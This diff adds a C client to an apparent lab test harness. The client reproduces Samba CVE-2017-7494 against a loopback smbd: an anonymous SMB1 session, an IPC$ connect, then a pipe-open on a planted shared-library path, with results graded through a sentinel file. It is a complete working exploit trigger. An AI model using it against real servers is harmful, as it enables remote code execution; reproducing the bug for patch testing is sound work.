@@ -1,0 +1,333 @@
+/* The P6 scenario wire client (CVE-2017-7494) — issue #213.
+ *
+ * The fixture reply wire lossifies binary replies (run 50794968652), so the
+ * SMB1 transactions are byte-exact guest-side C (the P4 pattern): static,
+ * libc-only, minimal SMB1 against the in-guest smbd on the guest loopback.
+ * Stage results publish through the host-read sentinel channel (the P7/P4
+ * oracle contract), bounded under the 128-byte read cap.
+ *
+ * Transaction chain:
+ *   S  NBSS + SMB1 NEGOTIATE (extended security, "NT LM 0.12").
+ *   A1 SESSION_SETUP_ANDX with an NTLMSSP NEGOTIATE (type 1) blob; the
+ *      server answers STATUS_MORE_PROCESSING_REQUIRED (0xC0000016) with its
+ *      challenge (the challenge content is not needed for an anonymous type
+ *      3, only its acceptance).
+ *   A2 SESSION_SETUP_ANDX with an NTLMSSP ANONYMOUS (type 3): every field
+ *      trio zero-length, flag NTLMSSP_NEGOTIATE_ANONYMOUS (0x800); the lab
+ *      smbd maps it onto the guest account.
+ *   T  TREE_CONNECT_ANDX to \\127.0.0.1\IPC$.
+ *   K  NT_CREATE_ANDX on \PIPE\srvsvc — the KNOWN-pipe positive control
+ *      (proves the SMB service itself serves, the M1-F2 analog).
+ *   X  NT_CREATE_ANDX on \PIPE\/scratch/share/libpwn.so — the published CVE
+ *      path: the vulnerable is_known_pipename stats the absolute pipe path
+ *      and dlopens it (the module constructor writes the sentinel); the
+ *      DSA-3876-1 patched build refuses path-bearing pipe names.
+ *
+ * Publication is one bounded line, "P6C UP=1 S=0 A=0 T=0 K=0 X=0" on the
+ * full-success path, or "P6C <stage>=F st=<ntstatus> tail=<hex>" at the
+ * first abnormal reply (the graded control behavior is exactly such an
+ * abnormal X — the harness grades whichever line appeared).
+ *
+ * Wire layout references (MS-CIFS): the 32-byte header spans 0..31; the
+ * WordCount byte sits at 32; the words span 33..32+2*wc; the ByteCount pair
+ * follows the words; the data area follows it. NBSS: 1 type byte, 1 flags
+ * byte, a 17-bit length in network order.
+ */
+#include <arpa/inet.h>
+#include <fcntl.h>
+#include <netinet/in.h>
+#include <poll.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <unistd.h>
+
+#define SENT "/scratch/rce-sentinel"
+#define PORT 445
+
+static uint8_t reqbuf[8192], rep[8192];
+static int replen;
+static int fd = -1;
+static uint16_t cur_tid, cur_uid, cur_mid = 0x100;
+static uint32_t caps = 0x80000044u; /* CAP_EXT_SEC | CAP_NT_SMBS | CAP_NT_STATUS */
+
+static void wr16(uint8_t *p, uint16_t v) { memcpy(p, &v, 2); }
+static void wr32(uint8_t *p, uint32_t v) { memcpy(p, &v, 4); }
+static uint16_t rd16(const uint8_t *p) { uint16_t v; memcpy(&v, p, 2); return v; }
+static uint32_t rd32(const uint8_t *p) { uint32_t v; memcpy(&v, p, 4); return v; }
+
+static int dial(void)
+{
+    struct sockaddr_in a;
+    memset(&a, 0, sizeof(a));
+    a.sin_family = AF_INET;
+    a.sin_port = htons(PORT);
+    a.sin_addr.s_addr = htonl(0x7f000001);
+    for (int i = 0; i < 24; i++) {
+        fd = socket(AF_INET, SOCK_STREAM, 0);
+        if (fd >= 0 && connect(fd, (struct sockaddr *)&a, sizeof(a)) == 0)
+            return 0;
+        if (fd >= 0)
+            close(fd);
+        usleep(250000);
+    }
+    fd = -1;
+    return -1;
+}
+
+/* One NBSS frame round trip; returns the reply NT status, or a negative
+ * I/O code on wire failure or silence (40 x 500ms poll budget). */
+static int txn(uint32_t smblen)
+{
+    uint8_t hdr[4] = { 0, 0, (uint8_t)(smblen >> 8), (uint8_t)smblen };
+    if (write(fd, hdr, 4) != 4)
+        return -100;
+    if (write(fd, reqbuf, smblen) != (ssize_t)smblen)
+        return -101;
+    struct pollfd p = { .fd = fd, .events = POLLIN };
+    for (int i = 0; i < 40; i++) {
+        if (poll(&p, 1, 500) != 1)
+            continue;
+        uint8_t rhdr[4];
+        uint32_t got = 0;
+        while (got < 4) {
+            ssize_t n = read(fd, rhdr + got, 4 - got);
+            if (n <= 0)
+                return -102;
+            got += (uint32_t)n;
+        }
+        uint32_t len = ((uint32_t)rhdr[2] << 8) | rhdr[3];
+        if (len < 32 || len > sizeof(rep) - 1)
+            return -103;
+        got = 0;
+        while (got < len) {
+            ssize_t n = read(fd, rep + got, len - got);
+            if (n <= 0)
+                return -104;
+            got += (uint32_t)n;
+        }
+        rep[len] = 0;
+        replen = (int)len;
+        return (int)rd32(rep + 5);
+    }
+    return -105;
+}
+
+static void publish(const char *line)
+{
+    long sf = syscall(SYS_openat, AT_FDCWD, SENT,
+                      O_WRONLY | O_CREAT | O_APPEND, 0644);
+    if (sf < 0)
+        return;
+    syscall(SYS_write, sf, line, strlen(line));
+    syscall(SYS_close, sf);
+}
+
+static void die(const char *stage, int status)
+{
+    char line[160];
+    int at = snprintf(line, sizeof(line), "P6C %s=F ", stage);
+    if (status < 0)
+        snprintf(line + at, sizeof(line) - at, "io=%d", status);
+    else {
+        at += snprintf(line + at, sizeof(line) - at,
+                       "st=%08x tail=", (uint32_t)status);
+        for (int i = 0; i < 16 && i < replen && at + 2 < (int)sizeof(line); i++)
+            at += snprintf(line + at, sizeof(line) - at, "%02x", rep[i]);
+    }
+    publish(line);
+    exit(1);
+}
+
+/* Demand one NT status from a just-sent transaction (named for the log). */
+static void expect(const char *stage_name, int status, uint32_t ok)
+{
+    if (status < 0 || (uint32_t)status != ok)
+        die(stage_name, status);
+}
+
+/* SMB1 header into reqbuf for `cmd`; the WordCount byte cursor to *wcp. */
+static void smb_hdr(uint8_t cmd, int *wcp)
+{
+    memset(reqbuf, 0, 128);
+    reqbuf[0] = 0xff; reqbuf[1] = 'S'; reqbuf[2] = 'M'; reqbuf[3] = 'B';
+    reqbuf[4] = cmd;
+    wr16(reqbuf + 10, 0xc801);          /* flags2: NT_STATUS|EXT_SEC|LONG_NAMES */
+    wr16(reqbuf + 26, (uint16_t)getpid());
+    wr16(reqbuf + 28, cur_uid);
+    wr16(reqbuf + 24, cur_tid);
+    cur_mid += 1;
+    wr16(reqbuf + 30, cur_mid);
+    *wcp = 33;                          /* WordCount byte position */
+}
+
+/* The NEGOTIATE uses wc=0: ByteCount directly follows the header. */
+static int send_negotiate(uint16_t nbytes)
+{
+    wr16(reqbuf + 33, nbytes);
+    return txn(35u + nbytes);           /* 33(wc) + 2(bc) + nbytes */
+}
+
+/* Message send for wc > 0: words span 33..32+2*wc, ByteCount after. */
+static int send_wc(int wc, uint16_t nbytes)
+{
+    int bcpos = 33 + 2 * wc;
+    wr16(reqbuf + bcpos, nbytes);
+    return txn((uint32_t)(bcpos + 2 + nbytes));
+}
+
+/* NT_CREATE_ANDX on a pipe; returns the reply NT status (the caller enforces
+ * the weak leg expectations itself — the graded X stage accepts whatever the
+ * daemon answers and reports it). */
+static int ntcreate(const char *stage_name, const char *pipename, uint32_t ok)
+{
+    int w, st, namelen = (int)strlen(pipename);
+    smb_hdr(0xa2, &w);
+    reqbuf[w++] = 24;                   /* WordCount */
+    reqbuf[w++] = 0xff;                 /* AndXCommand: none */
+    reqbuf[w++] = 0;                    /* AndXReserved */
+    wr16(reqbuf + w, 0); w += 2;        /* AndXOffset */
+    wr16(reqbuf + w, 0); w += 2;        /* Reserved */
+    wr16(reqbuf + w, (uint16_t)namelen); w += 2;  /* NameLength */
+    wr32(reqbuf + w, 0); w += 4;        /* CreateFlags */
+    wr16(reqbuf + w, 0); w += 2;        /* RootDirectoryFID */
+    wr32(reqbuf + w, 0x0012019fu); w += 4;        /* DesiredAccess */
+    wr32(reqbuf + w, 0); w += 4;        /* AllocationSize low */
+    wr32(reqbuf + w, 0); w += 4;        /* AllocationSize high */
+    wr16(reqbuf + w, 0); w += 2;        /* ExtFileAttributes */
+    wr16(reqbuf + w, 0x0007u); w += 2;  /* ShareAccess */
+    wr16(reqbuf + w, 0x0001u); w += 2;  /* CreateDisposition: OPEN */
+    wr16(reqbuf + w, 0); w += 2;        /* CreateOptions */
+    wr32(reqbuf + w, 2); w += 4;        /* Impersonation: identification */
+    wr16(reqbuf + w, 0); w += 2;        /* SecurityFlags */
+    wr16(reqbuf + w, 0); w += 2;        /* reserved (pc to 24 words) */
+    wr16(reqbuf + w, 0); w += 2;        /* reserved */
+    wr16(reqbuf + w, 0); w += 2;        /* reserved */
+    memcpy(reqbuf + w + 2, pipename, namelen); /* +2 skips the ByteCount */
+    st = send_wc(24, (uint16_t)namelen);
+    if (st < 0)
+        die(stage_name, st);
+    if (ok != 0xffffffffu && (uint32_t)st != ok)
+        die(stage_name, st);
+    return st;
+}
+
+int main(void)
+{
+    uint8_t *q;
+    char line[160];
+    int w, at, st;
+
+    if (dial() != 0) {
+        publish("P6C UP=0");
+        return 1;
+    }
+
+    /* ---- S: NEGOTIATE ------------------------------------------------ */
+    smb_hdr(0x72, &w);
+    at = 35;                            /* data area (33 wc + 2 ByteCount) */
+    reqbuf[at++] = 0x02;
+    memcpy(reqbuf + at, "NT LM 0.12", 10);
+    at += 10;
+    reqbuf[at++] = 0x00;
+    st = send_negotiate((uint16_t)(at - 35));
+    if (st < 0)
+        die("S", st);
+    if (rep[33] < 12)                   /* extended security replies wc=17 */
+        die("S", st);
+
+    /* ---- A1: SESSION SETUP ANDX (extended), NTLMSSP type 1 ------------ */
+    smb_hdr(0x73, &w);
+    reqbuf[w++] = 12;                   /* WordCount */
+    reqbuf[w++] = 0xff;                 /* AndXCommand: none */
+    reqbuf[w++] = 0;                    /* AndXReserved */
+    wr16(reqbuf + w, 0); w += 2;        /* AndXOffset */
+    wr16(reqbuf + w, 4096); w += 2;     /* MaxBufferSize */
+    wr16(reqbuf + w, 1); w += 2;        /* MaxMpxCount */
+    wr16(reqbuf + w, 0); w += 2;        /* VcNumber */
+    wr32(reqbuf + w, 0); w += 4;        /* SessionKey */
+    wr16(reqbuf + 48, 32);              /* w5..: SecurityBlobLength (w7) */
+    wr16(reqbuf + w, 0); w += 2;        /* Reserved */
+    wr32(reqbuf + w, caps); w += 4;     /* Capabilities */
+    {
+        static const uint8_t type1[32] = {
+            'N', 'T', 'L', 'M', 'S', 'S', 'P', 0,
+            0x01, 0x00, 0x00, 0x00,     /* NTLMSSP NEGOTIATE */
+            0x01, 0xb2, 0x00, 0x00,     /* UNICODE|NTLM|ALWAYS_SIGN */
+            0, 0, 0, 0, 0, 0, 0, 0,     /* domain trio */
+            0, 0, 0, 0, 0, 0, 0, 0      /* workstation trio */
+        };
+        memcpy(reqbuf + w, type1, 32);
+    }
+    expect("A", send_wc(12, 32), 0xc0000016u); /* MORE_PROCESSING_REQUIRED */
+
+    /* ---- A2: SESSION SETUP ANDX, NTLMSSP anonymous type 3 -------------- */
+    cur_uid = rd16(rep + 28);
+    smb_hdr(0x73, &w);
+    wr16(reqbuf + 28, cur_uid);
+    reqbuf[w++] = 12;
+    reqbuf[w++] = 0xff;
+    reqbuf[w++] = 0;
+    wr16(reqbuf + w, 0); w += 2;
+    wr16(reqbuf + w, 4096); w += 2;
+    wr16(reqbuf + w, 1); w += 2;
+    wr16(reqbuf + w, 0); w += 2;
+    wr32(reqbuf + w, 0); w += 4;
+    wr16(reqbuf + 48, 64);              /* SecurityBlobLength */
+    wr16(reqbuf + w, 0); w += 2;
+    wr32(reqbuf + w, caps); w += 4;
+    {
+        uint8_t type3[64];
+        memset(type3, 0, sizeof(type3));
+        memcpy(type3, "NTLMSSP\0", 8);
+        wr32(type3 + 8, 3);             /* NTLMSSP AUTHENTICATE */
+        wr32(type3 + 12, 0x00000a01u);  /* UNICODE|NTLM|ANONYMOUS */
+        /* all six LM/NT/domain/user/workstation/session-key trios stay
+         * zero-length at offsets 16..63 — the anonymous form */
+        memcpy(reqbuf + w, type3, 64);
+    }
+    expect("A", send_wc(12, 64), 0);
+    cur_uid = rd16(rep + 28);
+
+    /* ---- T: TREE CONNECT ANDX to IPC$ ---------------------------------- */
+    smb_hdr(0x75, &w);
+    wr16(reqbuf + 24, cur_tid);
+    reqbuf[w++] = 4;                    /* WordCount */
+    reqbuf[w++] = 0xff;
+    reqbuf[w++] = 0;
+    wr16(reqbuf + w, 0); w += 2;        /* AndXOffset */
+    wr16(reqbuf + w, 0); w += 2;        /* Flags */
+    wr16(reqbuf + w, 1); w += 2;        /* PasswordLength */
+    /* ByteCount at 33+2*4=41; data at 43: the password byte, the path, the
+     * service string */
+    reqbuf[43] = 0x00;                  /* the one password byte */
+    q = reqbuf + 44;
+    memcpy(q, "\\\\127.0.0.1\\IPC$", 14);
+    q += 14;
+    *q++ = 0;
+    memcpy(q, "IPC$", 4);
+    q += 4;
+    *q++ = 0;
+    expect("T", send_wc(4, (uint16_t)(q - reqbuf - 43)), 0);
+    cur_tid = rd16(rep + 24);
+
+    /* ---- K: positive control, a KNOWN pipe ------------------------------ */
+    if (ntcreate("K", "\\PIPE\\srvsvc", 0) != 0)
+        return 1;
+
+    /* ---- X: the published CVE create, absolute pipe path ----------------- */
+    /* The vulnerable dlopen fires inside this create, writing the uid record
+     * into the sentinel BEFORE this publication — the record is appended,
+     * never truncated (the module's evidence precedes the client's view). */
+    {
+        int xst = ntcreate("X", "\\PIPE\\/scratch/share/libpwn.so", 0xffffffffu);
+        snprintf(line, sizeof(line),
+                 "P6C UP=1 S=0 A=0 T=0 K=0 X=%08x", (uint32_t)xst);
+    }
+    publish(line);
+    sleep(5);
+    return 0;
+}
